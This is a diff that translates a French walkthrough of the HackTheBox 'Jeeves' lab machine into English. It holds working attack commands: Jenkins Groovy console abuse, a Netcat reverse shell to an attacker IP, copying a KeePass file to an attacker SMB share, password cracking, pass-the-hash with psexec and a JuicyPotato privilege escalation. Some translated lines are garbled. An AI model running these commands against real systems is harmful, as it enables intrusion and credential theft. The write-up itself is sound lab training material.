@@ -34,23 +34,23 @@ layout:
 * Alternate Data Streams (ADS)
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap
 
 <figure><img src="../../../.gitbook/assets/image (898).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (899).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.63 -oG allPorts
@@ -58,15 +58,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.63 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{C40E6757-C774-4E02-9C5D-EEA5CEEF2468}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (80,135,445,50000)
+Using the extractPorts function to in a concise format display open ports and copy them into the clipboard (80.135.445.50000)
 
 <figure><img src="../../../.gitbook/assets/image (900).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port Version Scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p80,135,445,50000 10.10.10.63 -oN targeted
@@ -78,7 +78,7 @@ nmap -sCV -p80,135,445,50000 10.10.10.63 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (903).png" alt=""><figcaption></figcaption></figure>
 
-Le port HTTP redirige constamment vers une page `error.html`. Aucune autre information exploitable n'a été trouvée.
+The HTTP port constantly redirects to a `error.html` page. No other usable information was found.
 
 <figure><img src="../../../.gitbook/assets/image (904).png" alt=""><figcaption></figcaption></figure>
 
@@ -86,7 +86,7 @@ Le port HTTP redirige constamment vers une page `error.html`. Aucune autre infor
 
 ### Port 445 - SMB
 
-Nous tentons d'énumérer les partages SMB avec `smbmap` et `smbclient` :
+We try to list SMB shares with `smbmap` and `smbclient`:
 
 ```bash
 smbmap -H 10.10.10.63 -u 'null'
@@ -97,19 +97,19 @@ smbmap -H 10.10.10.63
 smbclient -L 10.10.10.63 -N
 ```
 
-Cependant, la session échoue avec l'erreur suivante :
+However, the session fails with the following error:
 
 ```
 session setup failed: NT_STATUS_ACCESS_DENIED
 ```
 
-Nous utilisons `crackmapexec` pour collecter des informations sur la machine :
+We use `crackmapexec` to collect machine information:
 
 ```bash
 crackmapexec smb 10.10.10.63
 ```
 
-Résultat :
+Outcome:
 
 * **OS** : Windows 10 Pro 10586 x64
 * **Nom de la machine** : JEEVES
@@ -121,13 +121,13 @@ Résultat :
 
 <figure><img src="../../../.gitbook/assets/image (907).png" alt=""><figcaption></figcaption></figure>
 
-Nous lançons un scan de répertoires avec `gobuster` pour explorer le contenu du service HTTP :
+We launch a directory scan with `gobuster` to explore the content of the HTTP service:
 
 ```bash
 gobuster dir -u http://10.10.10.63:50000/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 200
 ```
 
-Nous découvrons le répertoire **/askjeeves**
+We discover the directory **/askjeeves**
 
 <figure><img src="../../../.gitbook/assets/image (908).png" alt=""><figcaption></figcaption></figure>
 
@@ -135,13 +135,13 @@ Nous découvrons le répertoire **/askjeeves**
 
 <figure><img src="../../../.gitbook/assets/image (909).png" alt=""><figcaption></figcaption></figure>
 
-**Jenkins - Exécution de scripts Groovy**
+**Jenkins - Groovy script execution**
 
-Le CMS Jenkins est accessible et l'option **Script Console** est activée, ce qui nous permet d'exécuter des scripts Groovy.
+The CMS Jenkins is accessible and the **Script Console** option is enabled, allowing us to run Groovy scripts.
 
 <figure><img src="../../../.gitbook/assets/image (910).png" alt=""><figcaption></figcaption></figure>
 
-Exemple de commande pour tester l'exécution :
+Example command to test execution:
 
 ```groovy
 println "ipconfig".execute().text
@@ -153,15 +153,15 @@ println "ipconfig".execute().text
 
 #### **Reverse Shell via Groovy Script Console**
 
-Pour obtenir un accès à distance, nous procédons comme suit :
+To obtain remote access, we proceed as follows:
 
-1. **Mettre en écoute notre machine sur le port 443** :
+1. ** Listen to our machine on port 443**:
 
 ```bash
 rlwrap nc -nvlp 443
 ```
 
-2. **Exécuter le script suivant dans la console Groovy** pour établir une reverse shell :
+2. ** Run the following script in the Groovy** console to establish a shell reverse:
 
 {% code overflow="wrap" %}
 ```groovy
@@ -180,21 +180,21 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## **Privilege Escalation**
 
-## **Méthode 1 : Crackage du fichier Keepass**
+## **Method 1: Keepass file crack**
 
-Dans le répertoire **Documents** de l'utilisateur **Kosure**, nous trouvons un fichier avec l'extension **.kdbx** (fichier Keepass).
+In the **Documents** directory of the user **Kosure**, we find a file with the **.kdbx** extension (Keepass file).
 
 <figure><img src="../../../.gitbook/assets/{B4F89894-B8DC-43D7-8F49-C5C0AD0387CD}.png" alt=""><figcaption></figcaption></figure>
 
-**Transfert du fichier Keepass vers notre machine hôte**\
-Nous créons un serveur SMB depuis notre machine Linux pour transférer le fichier. Pour cela, nous utilisons `smbserver.py` :
+** Transfer from Keepass file to our host machine**\
+We create an SMB server from our Linux machine to transfer the file. For this we use `smbserver.py`:
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
 **Transfert depuis Windows**\
-Depuis la machine Windows, nous copions le fichier **CEH.kdbx** vers notre machine hôte :
+From Windows machine, we copy the **CEH.kdbx** file to our host machine:
 
 ```powershell
 copy C:\Users\kohsuke\Documents\CEH.kdbx \\10.10.14.9\share\
@@ -202,9 +202,9 @@ copy C:\Users\kohsuke\Documents\CEH.kdbx \\10.10.14.9\share\
 
 <figure><img src="../../../.gitbook/assets/image (895).png" alt=""><figcaption></figcaption></figure>
 
-### **Extraction du hash du fichier KDBX**
+### **KDBX file hash extract**
 
-Pour extraire le hash du fichier **KDBX**, nous utilisons l'outil **keepass2john**, qui fait partie de **John the Ripper** :
+To extract the hash from the **KDBX** file, we use the **keepass2john** tool, which is part of **John the Ripper**:
 
 ```bash
 keepass2john CEH.kdbx
@@ -214,25 +214,25 @@ keepass2john CEH.kdbx
 
 ### **Crackage du hash**
 
-Nous utilisons **John the Ripper** pour effectuer une attaque par force brute sur le hash extrait, avec la liste de mots de passe **rockyou.txt** :
+We use **John the Ripper** to perform a brute force attack on the extract hash, with the **rockyou password list. txt**:
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ```
 
-Le mot de passe découvert est :
+The password discovered is:
 
 * `moonshine1`
 
 <figure><img src="../../../.gitbook/assets/{73E24078-BE61-4C21-B2AF-291236ECEF55}.png" alt=""><figcaption></figcaption></figure>
 
-### **Visualisation du contenu du fichier Keepass**
+### **Visualization of Keepass content**
 
-Nous utilisons **KeepassXC** pour ouvrir et visualiser le contenu du fichier **Keepass**
+We use **KeepassXC** to open and view the content of **Keepass**
 
 <figure><img src="../../../.gitbook/assets/{56F3C508-D64D-447F-931A-D205498BA437}.png" alt=""><figcaption></figcaption></figure>
 
-Après avoir entré le mot de passe **moonshine1**, nous accédons à plusieurs mots de passe, dont un hash NTLM v2 pour l'utilisateur **Administrator** :
+After entering the **moonshine1** password, we access several passwords, including a NTLM v2 hash for the user **Administrator**:
 
 <figure><img src="../../../.gitbook/assets/{56F3C508-D64D-447F-931A-D205498BA437}.png" alt=""><figcaption></figcaption></figure>
 
@@ -240,33 +240,33 @@ Après avoir entré le mot de passe **moonshine1**, nous accédons à plusieurs 
 aad3b435b51404eeaad3b435b51404ee:e0fb1fb85756c24235ff238cbe81fe00
 ```
 
-#### **Vérification du hash NTLM v2 avec CrackMapExec**
+#### ** Audit of NTLM v2 hash with CrackMapExec**
 
-Nous vérifions si le hash correspond à un compte **Administrator** avec **CrackMapExec** :
+We check if the hash corresponds to an account **Administrator** with **CrackMapExec**:
 
 ```bash
 crackmapexec smb 10.10.10.63 -u 'Administrator' -H 'aad3b435b51404eeaad3b435b51404ee:e0fb1fb85756c24235ff238cbe81fe00'
 ```
 
-Le hash est valide, et nous pouvons maintenant procéder à une attaque **PassTheHash**.
+The hash is valid, and we can now carry out an attack **PassTheHash**.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/{482B7D81-5A5E-419F-BF3B-4CBC713C9747}.png" alt=""><figcaption></figcaption></figure></div>
 
 ### **PassTheHash - PsExec**
 
-Nous utilisons **PsExec** pour nous connecter à la machine cible en utilisant le hash NTLM v2 découvert. Cela nous donne des privilèges administratifs
+We use **PsExec** to connect to the target machine using the discovered NTLM v2. This gives us administrative privileges
 
 ```bash
 psexec.py WORKGROUP/Administrator@10.10.10.63 -hashes :e0fb1fb85756c24235ff238cbe81fe00
 ```
 
-Nous avons maintenant un accès complet en tant qu'administrateur.
+We now have full access as an administrator.
 
 <figure><img src="../../../.gitbook/assets/image (894).png" alt=""><figcaption></figcaption></figure>
 
-## **Méthode 2 : Exploitation du privilège SeImpersonatePrivilege**
+## **Method 2: Exploitation of the SeImpersonatePrivilege Privilege**
 
-Nous avons constaté que l’utilisateur possède le privilège `SeImpersonatePrivilege`, ce qui le rend vulnérable à certaines techniques d'élévation de privilèges. La commande ci-dessous nous confirme la présence de ce privilège :
+We found that the user has the `SeImpersonatePrivilege` privilege, making him vulnerable to certain privilege enhancement techniques. The command below confirms the presence of this privilege:
 
 ```bash
 whoami /priv
@@ -274,15 +274,15 @@ whoami /priv
 
 <figure><img src="../../../.gitbook/assets/image (897).png" alt=""><figcaption></figcaption></figure>
 
-Pour exploiter cette vulnérabilité, nous utiliserons **JuicyPotato**, un outil bien connu pour abuser de ce privilège dans le contexte Windows.
+To exploit this vulnerability, we will use **JuicyPotato**, a well-known tool to abuse this privilege in the Windows context.
 
-**Téléchargement des Outils Nécessaires**
+**Download Required Tools**
 
 {% embed url="https://github.com/ohpe/juicy-potato/releases/tag/v0.1" %}
 
 {% embed url="https://eternallybored.org/misc/netcat/" %}
 
-**Démarrage d'un serveur SmbFolder** sur notre machine d'attaque pour servir les fichiers:
+**Start a SmbFolder** server on our attack machine to serve the files:
 
 ```bash
 smbserver.py share $(pwd) -smb2support
@@ -296,17 +296,17 @@ smbserver.py share $(pwd) -smb2support
 
 <figure><img src="../../../.gitbook/assets/{061A85D2-FCDB-4478-AE90-B9D23EC15D76}.png" alt=""><figcaption></figcaption></figure>
 
-**Exécution de JuicyPotato pour l’Privilege Escalation**
+**Execution of JuicyPotato for the Escalation Privilege**
 
-Nous allons maintenant exécuter JuicyPotato pour obtenir une session privilégiée. La commande suivante lance JuicyPotato, qui exécute `cmd.exe` avec des privilèges élevés et initie une connexion vers notre machine d'attaque via Netcat :
+We will now run JuicyPotato to get a privileged session. The following command launches JuicyPotato, which runs `cmd.exe` with high privileges and initiates a connection to our attack machine via Netcat:
 
 ```powershell
 .\JP.exe -t * -l 1337 -p C:\Windows\System32\cmd.exe -a "/c C:\Windows\Temp\privesc\nc64.exe -e cmd 10.10.14.9 1234"
 ```
 
-**Connexion à la Session Élevée**
+**Login to High Session**
 
-Pour intercepter la connexion, nous nous mettons en écoute sur le port 1234 :
+To intercept the connection, we listen to port 1234:
 
 ```bash
 rlwrap nc -nvlp 1234
@@ -316,31 +316,31 @@ rlwrap nc -nvlp 1234
 
 ## Flag root - ADS
 
-> Les flux de données alternatifs (ADS) sont une fonctionnalité des systèmes de fichiers **NTFS** sous Windows qui permet d'associer plusieurs flux de données à un seul fichier. Ces flux supplémentaires peuvent contenir des informations cachées qui ne sont pas visibles lors de l'inspection traditionnelle du fichier. Nous allons exploiter cette fonctionnalité pour découvrir le **flag root**.
+> Alternative data streams (ADS) are a feature of **NTFS** file systems under Windows that allows to associate multiple data streams with a single file. These additional streams may contain hidden information that is not visible during the traditional file inspection. We will use this feature to discover the **flag root**.
 
 <figure><img src="../../../.gitbook/assets/image (2618).png" alt=""><figcaption></figcaption></figure>
 
-#### **1. Vérification des flux de données alternatifs (ADS)**
+#### **1. Alternative Data Streams (ADS) Check**
 
-Nous commençons par vérifier si le fichier **hm.txt** situé sur le bureau de l'utilisateur **Administrator** contient des flux de données alternatifs. Pour cela, nous utilisons la commande suivante :
+We begin by checking if the **hm.txt** file located on the user's desktop **Administrator** contains alternative data streams. To do this, we use the following command:
 
 ```bash
 dir /r C:\Users\Administrator\Desktop\hm.txt
 ```
 
-Cette commande liste tous les flux de données alternatifs associés au fichier **hm.txt**. Si un flux de données alternatif est présent, il sera affiché.
+This command lists all alternative data streams associated with **hm.txt** file. If an alternative data stream is present, it will be displayed.
 
 <figure><img src="../../../.gitbook/assets/image (2619).png" alt=""><figcaption></figcaption></figure>
 
-#### **2. Visualisation du contenu d'un flux de données alternatif**
+#### **2. Viewing the content of an alternative data stream**
 
-Si nous trouvons un flux de données alternatif associé au fichier, nous pouvons afficher son contenu avec la commande suivante :
+If we find an alternative data stream associated with the file, we can display its content with the following command:
 
 ```powershell
 more < C:\Users\Administrator\Desktop\hm.txt:root.txt
 ```
 
-Cela nous permet de lire le contenu du flux **root.txt** et de récupérer le **flag root :)**
+This allows us to read the content of the **root.txt** stream and recover the **flag root:)**
 
 <figure><img src="../../../.gitbook/assets/{9BEF4608-9E98-4CFF-9CDA-891D64DD7959}.png" alt=""><figcaption></figcaption></figure>
 
